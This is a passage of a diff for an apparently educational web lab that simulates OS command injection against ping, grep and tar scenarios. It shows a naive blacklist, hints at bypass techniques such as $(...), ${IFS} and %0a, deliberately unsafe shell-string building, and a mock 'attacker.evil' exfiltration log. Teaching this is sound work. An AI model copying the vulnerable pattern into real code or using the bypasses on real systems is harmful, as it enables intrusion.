+                        blockedMsg: `🛡️ Request rejected by Allowlist validation (${allow.rule}).`,
+                        steps,
+                        elapsedMs: Math.max(4, Math.round(performance.now() - startTime)),
+                        isBlind: scen === "backup"
+                    });
+                    return;
+                }
+
+                // Safe direct execution without shell
+                const ctx = { baseBin: scen === "ping" ? "ping" : scen === "grep" ? "grep" : "tar", isInjected: false, executedProcesses: [], sleepMs: 0, createdFiles: [] };
+                let res;
+                if (scen === "ping") res = runSingleCommand(`ping -c 2 ${rawInput}`, "", ctx);
+                else if (scen === "grep") res = runSingleCommand(`grep -i "${rawInput}" /var/log/auth.log`, "", ctx);
+                else res = runSingleCommand(`tar -czf /tmp/backup.tar.gz /app/docs/${rawInput}`, "", ctx);
+
+                steps.push({
+                    type: "safe",
+                    title: "Safely executed via execve() (shell=False)",
+                    desc: "No /bin/sh spawned. All arguments were passed safely as separate array elements.",
+                    code: ctx.executedProcesses.join(" | ")
+                });
+
+                finishExecution({
+                    stdout: res.stdout,
+                    exitCode: res.exitCode,
+                    steps,
+                    elapsedMs: Math.max(12, Math.round(performance.now() - startTime)),
+                    isBlind: scen === "backup"
+                });
+                return;
+            }
+
+            // MODE 2: NAIVE BLACKLIST
+            if (state.mode === "blacklist") {
+                const hits = checkNaiveBlacklist(rawInput);
+                if (hits.length > 0) {
+                    steps.push({
+                        type: "blocked",
+                        title: "Blocked by Naive Blacklist",
+                        desc: `Forbidden token(s) detected: ${hits.join(", ")}.`,
+                        code: "Classroom tip: Try a yellow 'Blacklist Bypass' preset (using $(...), ${IFS}, %0a, or wildcards)!"
+                    });
+                    finishExecution({
+                        stdout: "",
+                        exitCode: 403,
+                        blockedMsg: `🛡️ Blocked by Naive Blacklist (${hits.join(", ")}). Now try a yellow Blacklist Bypass preset!`,
+                        steps,
+                        elapsedMs: Math.max(5, Math.round(performance.now() - startTime)),
+                        isBlind: scen === "backup"
+                    });
+                    return;
+                } else {
+                    steps.push({
+                        type: "warn",
+                        title: "Naive Blacklist bypassed!",
+                        desc: "No forbidden tokens (;, &&, |, cat, space) found. Input is forwarded to /bin/sh -c."
+                    });
+                }
+            }
+
+            // BUILD SHELL COMMAND
+            let fullCmd = "";
+            let baseBin = "";
+            if (scen === "ping") {
+                fullCmd = `ping -c 2 ${rawInput}`;
+                baseBin = "ping";
+            } else if (scen === "grep") {
+                fullCmd = `grep -i "${rawInput}" /var/log/auth.log`;
+                baseBin = "grep";
+            } else {
+                fullCmd = `tar -czf /tmp/backup.tar.gz /app/docs/${rawInput}`;
+                baseBin = "tar";
+            }
+
+            const ctx = {
+                baseBin,
+                isInjected: false,
+                executedProcesses: [],
+                sleepMs: 0,
+                createdFiles: []
+            };
+
+            const res = executeShellLine(fullCmd, ctx);
+            const didInject = ctx.executedProcesses.length > 1 || ctx.isInjected || ctx.createdFiles.length > 0 || ctx.sleepMs > 0;
+
+            steps.push({
+                type: didInject ? "vuln" : "safe",
+                title: didInject ? "OS Command Injection executed in /bin/sh!" : "Shell command executed normally",
+                desc: didInject
+                    ? `The shell executed ${ctx.executedProcesses.length} OS process(es) with www-data privileges.`
+                    : "Only the intended base command was executed.",
+                code: ctx.executedProcesses.join("  →  ")
+            });
+
+            if (ctx.createdFiles.length > 0) {
+                steps.push({
+                    type: "vuln",
+                    title: `File written via output redirect (>)`,
+                    desc: `File created in the virtual filesystem. Check Tab 2 (Filesystem)!`,
+                    code: ctx.createdFiles.join(", ")
+                });
+            }
+
+            // Simulate real sleep delay for Time-Based Blind CMDi
+            if (ctx.sleepMs > 0) {
+                runSleepAnimation(ctx.sleepMs, () => {
+                    finishExecution({
+                        stdout: res.stdout,
+                        exitCode: res.exitCode,
+                        steps,
+                        elapsedMs: ctx.sleepMs + 18,
+                        isBlind: scen === "backup",
+                        wasInjected: didInject
+                    });
+                });
+            } else {
+                finishExecution({
+                    stdout: res.stdout,
+                    exitCode: res.exitCode,
+                    steps,
+                    elapsedMs: Math.max(14, Math.round(performance.now() - startTime) + 12),
+                    isBlind: scen === "backup",
+                    wasInjected: didInject
+                });
+            }
+        }
+
+        function runSleepAnimation(totalMs, onDone) {
+            state.isRunning = true;
+            const box = document.getElementById("blind-timer-box");
+            const fill = document.getElementById("blind-timer-fill");
+            const msLabel = document.getElementById("blind-timer-ms");
+            box.style.display = "block";
+            fill.style.width = "0%";
+            document.getElementById("app-output").innerHTML = `<span style="color:#e9d5ff;">⏳ Waiting for server response...</span>`;
+
+            const start = performance.now();
+            const interval = setInterval(() => {
+                const elapsed = performance.now() - start;
+                const pct = Math.min(100, (elapsed / totalMs) * 100);
+                fill.style.width = pct + "%";
+                msLabel.textContent = Math.round(elapsed) + " ms";
+                document.getElementById("response-time-badge").textContent = Math.round(elapsed) + " ms";
+
+                if (elapsed >= totalMs) {
+                    clearInterval(interval);
+                    state.isRunning = false;
+                    onDone();
+                }
+            }, 60);
+        }
+
+        function finishExecution({ stdout, exitCode, blockedMsg, steps, elapsedMs, isBlind, wasInjected }) {
+            document.getElementById("response-time-badge").textContent = elapsedMs + " ms";
+            document.getElementById("exit-code-label").textContent = "exit code: " + exitCode;
+            const outEl = document.getElementById("app-output");
+            const termEl = document.getElementById("terminal-output");
+
+            if (blockedMsg) {
+                outEl.innerHTML = `<div class="alert-card alert-warning"><strong>${esc(blockedMsg)}</strong></div>`;
+                termEl.textContent = "www-data@campus-ops:/app$ # Blocked before execution.";
+            } else if (isBlind) {
+                // Blind CMDi: NEVER show stdout in app-output!
+                const ok = exitCode === 0;
+                outEl.innerHTML = `
+                    <div class="alert-card ${ok ? 'alert-success' : 'alert-danger'}">
+                        <strong>${ok ? '✅ Backup job completed (exit code 0)' : '❌ Backup failed (exit code ' + exitCode + ')'}</strong>
+                        <div style="font-size:0.78rem;margin-top:4px;opacity:0.9;">
+                            Response time: <strong>${elapsedMs} ms</strong> — <em>Blind scenario: application never displays terminal output. Check Tab 2 (Filesystem) or Tab 3 (attacker.evil)!</em>
+                        </div>
+                    </div>`;
+                termEl.textContent = `www-data@campus-ops:/app$ [BACKGROUND PROCESS]\n${stdout || "(no stdout / written to file or sent OOB)"}`;
+            } else {
+                outEl.innerHTML = `
+                    <div style="font-family:var(--font-mono);font-size:0.78rem;white-space:pre-wrap;word-break:break-word;max-height:190px;overflow-y:auto;color:${wasInjected ? '#fecaca' : '#d1fae5'};">${esc(stdout || "(no output)")}</div>`;
+                termEl.textContent = `www-data@campus-ops:/app$\n${stdout || "(no output)"}`;
+            }
+
+            renderTrace(steps);
+            renderVfs();
+            renderOobLogs();
+        }
+
+        /* =========================================================
+           9. RENDERING: TRACE, VFS, OOB & OWASP CODE
+           ========================================================= */
+        function renderTrace(steps) {
+            const el = document.getElementById("trace-steps");
+            el.innerHTML = steps.map((s, idx) => `
+                <div class="step-item ${s.type}">
+                    <div class="step-num">${idx + 1}</div>
+                    <div style="min-width:0;flex:1;">
+                        <div class="step-title">${esc(s.title)}</div>
+                        <div class="step-desc">${esc(s.desc)}</div>
+                        ${s.code ? `<div class="step-code">${esc(s.code)}</div>` : ""}
+                    </div>
+                </div>
+            `).join("");
+        }
+
+        function renderVfs() {
+            const container = document.getElementById("vfs-container");
+            const badge = document.getElementById("badge-vfs");
+            const totalAlerts = state.leakedFiles.size + state.createdFiles.size;
+            badge.textContent = totalAlerts;
+            badge.classList.toggle("visible", totalAlerts > 0);
+
+            container.innerHTML = Object.entries(state.vfs).map(([path, content]) => {
+                const isLeaked = state.leakedFiles.has(path);
+                const isCreated = state.createdFiles.has(path);
+                const isOpen = state.openVfsPaths.has(path) || isCreated;
+
+                return `
+                    <div class="vfs-item ${isLeaked ? 'leaked' : ''} ${isCreated ? 'created' : ''}">
+                        <div class="vfs-top">
+                            <span class="vfs-path" onclick="toggleVfsFile('${esc(path)}')">📄 ${esc(path)}</span>
+                            <div style="display:flex;align-items:center;gap:6px;">
+                                ${isLeaked ? '<span class="vfs-badge-leak">LEAKED</span>' : ''}
+                                ${isCreated ? '<span class="vfs-badge-created">CREATED</span>' : ''}
+                                <button class="btn-mini" onclick="toggleVfsFile('${esc(path)}')">${isOpen ? 'Hide' : 'View'}</button>
+                            </div>
+                        </div>
+                        <div class="vfs-content ${isOpen ? 'open' : ''}">${esc(content)}</div>
+                    </div>`;
+            }).join("");
+        }
+
+        function toggleVfsFile(path) {
+            if (state.openVfsPaths.has(path)) state.openVfsPaths.delete(path);
+            else state.openVfsPaths.add(path);
+            renderVfs();
+        }
+
+        function logOobHit(url, tool) {
+            const time = new Date().toLocaleTimeString("en-GB", { hour: "2-digit", minute: "2-digit", second: "2-digit" });
+            let decoded = "";
+            const qIdx = url.indexOf("?");
+            if (qIdx !== -1) {
+                try { decoded = decodeURIComponent(url.slice(qIdx + 1)); }
+                catch (e) { decoded = url.slice(qIdx + 1); }
+            }
+            state.oobLogs.unshift({ time, tool, ip: "145.94.20.15 (campus-ops)", url, decoded });
+        }
+
+        function renderOobLogs() {
+            const container = document.getElementById("oob-container");
+            const badge = document.getElementById("badge-oob");
+            badge.textContent = state.oobLogs.length;
+            badge.classList.toggle("visible", state.oobLogs.length > 0);
+
+            if (state.oobLogs.length === 0) {
+                container.innerHTML = `<div style="font-family:var(--font-mono);font-size:0.78rem;color:var(--text-dim);padding:12px;background:#050811;border:1px solid var(--border);border-radius:8px;">[attacker.evil:80] Listening for incoming exfiltration requests...</div>`;
+                return;
+            }
+
+            container.innerHTML = state.oobLogs.map(l => `
+                <div class="oob-entry">
+                    <div style="color:#fca5a5;font-weight:700;margin-bottom:4px;">[${l.time}] GET from ${esc(l.ip)} (via ${esc(l.tool)})</div>
+                    <div style="color:#cbd5e1;word-break:break-all;margin-bottom:5px;">${esc(l.url)}</div>
+                    ${l.decoded ? `<div style="color:#fef08a;">🔓 Exfiltrated data: ${esc(l.decoded)}</div>` : ""}
+                </div>
+            `).join("");
+        }
+
+        function clearOobLogs() {
+            state.oobLogs = [];
+            renderOobLogs();
+        }
+
+        function renderCodeCompare() {
+            const ex = CODE_EXAMPLES[state.codeLang];
+            document.getElementById("code-compare-container").innerHTML = `
+                <div class="code-card" style="border-color:var(--danger-border);">
+                    <div class="code-card-head">
+                        <span style="color:#fca5a5;">❌ Vulnerable (Spawns OS shell)</span>
+                        <span class="mode-pill pill-danger" style="font-size:0.65rem;">shell=True</span>
+                    </div>
+                    <div class="code-block"><span class="c-bad">${esc(ex.bad)}</span></div>
+                </div>
+                <div class="code-card" style="border-color:var(--success-border);">
+                    <div class="code-card-head">
+                        <span style="color:#6ee7b7;">✅ Secure (OWASP: No shell + Allowlist)</span>
+                        <span class="mode-pill pill-success" style="font-size:0.65rem;">shell=False</span>
+                    </div>
+                    <div class="code-block"><span class="c-good">${esc(ex.good)}</span></div>
+                </div>`;
+        }
+
+        // Start application
+        window.onload = init;
+    </script>
+</body>
+</html>
